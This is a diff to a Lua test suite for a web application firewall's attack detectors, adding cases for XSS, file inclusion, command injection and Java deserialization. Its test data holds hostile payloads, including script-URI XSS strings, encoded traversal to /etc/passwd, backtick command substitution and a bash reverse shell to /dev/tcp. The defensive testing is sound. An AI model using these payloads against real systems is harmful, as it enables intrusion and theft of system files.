@@ -32,7 +32,7 @@ end
 local function check(id, value, kind, name)
     local module = engine.BY_ID[id]
     assert.is_truthy(module, id)
-    local item = { kind = kind or 'arg', name = name, value = value }
+    local item = { kind = kind or 'arg', name = name and name:lower(), value = value }
     assert.is_truthy(module.kinds[item.kind], id .. ' does not look at ' .. item.kind)
     local view = decode.new(value):view(module.steps_list)
     return module.check(view, item, { detector = detector })
@@ -69,6 +69,15 @@ describe('M7-08 modules', function()
             caught('xss', '&lt;script&gt;alert(1)')
             caught('xss', '\\u003cscript\\u003e')
             passed('xss', 'hello world')
+            -- What libinjection does not look for, which the module adds: script URIs and slash-separated handlers.
+            caught('xss', 'javascript:alert(1)')
+            caught('xss', 'JaVaScRiPt:alert(1)')
+            caught('xss', '<a href="jav&#x09;ascript:alert(1)">x</a>')
+            caught('xss', 'data:text/html;base64,PHNjcmlwdD4=')
+            caught('xss', '<img/src=x/onerror=alert(1)>')
+            passed('xss', 'javascript: the good parts')
+            passed('xss', 'I wrote a < b and c > d on x = 5')
+            passed('xss', 'data:image/png;base64,iVBORw0KGgo=')
             passed('sqli', 'plain text')
         end)
 
@@ -132,6 +141,11 @@ describe('M7-08 modules', function()
             passed('file_include', 'http://example.com/page.php', 'arg', 'redirect')
             passed('file_include', 'https://example.com/docs', 'arg', 'page')
         end)
+        it('reads overlong UTF-8 slashes, and a data URI of an image is no file', function()
+            caught('file_include', '..%c0%af..%c0%afetc/passwd')
+            passed('file_include', 'data:image/png;base64,iVBORw0KGgo=')
+            caught('file_include', 'data:text/plain;base64,PD9waHAgPz4=')
+        end)
         it('a path with .. in it is an attack, as no client sends one', function()
             caught('file_include', '/static/../../etc/passwd', 'path')
             caught('file_include', '/a/%2e%2e/b', 'path')
@@ -148,6 +162,11 @@ describe('M7-08 modules', function()
                 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1', 'a; echo $PATH' }) do
                 caught('cmd_injection', value)
             end
+        end)
+        it('does not take inline code between backticks for a command unless the command is a strong one', function()
+            passed('cmd_injection', 'Is `echo $HOME` safe to run?')
+            caught('cmd_injection', 'x`id`')
+            caught('cmd_injection', 'x`cat /etc/passwd`')
         end)
         it('lets prose, names and ordinary parameters through', function()
             for _, value in ipairs({ 'cat food', 'Tom & Jerry', 'rock; paper; scissors', 'a=1&id=5&type=2', 'ls',
@@ -208,6 +227,9 @@ describe('M7-08 modules', function()
             caught('java_deserialization', '<java version="1.8"><object class="java.lang.ProcessBuilder"><array class="java.lang.String" length="1"></array></object></java>', 'body')
             passed('java_deserialization', '{"@type":"MyDto","name":"x"}', 'body')
             passed('java_deserialization', '<java>coffee</java>', 'body')
+            -- A JSON parser hands the member and its value apart.
+            caught('java_deserialization', 'com.sun.rowset.JdbcRowSetImpl', 'json_value', '@type')
+            passed('java_deserialization', 'MyDto', 'json_value', '@type')
         end)
     end)
 
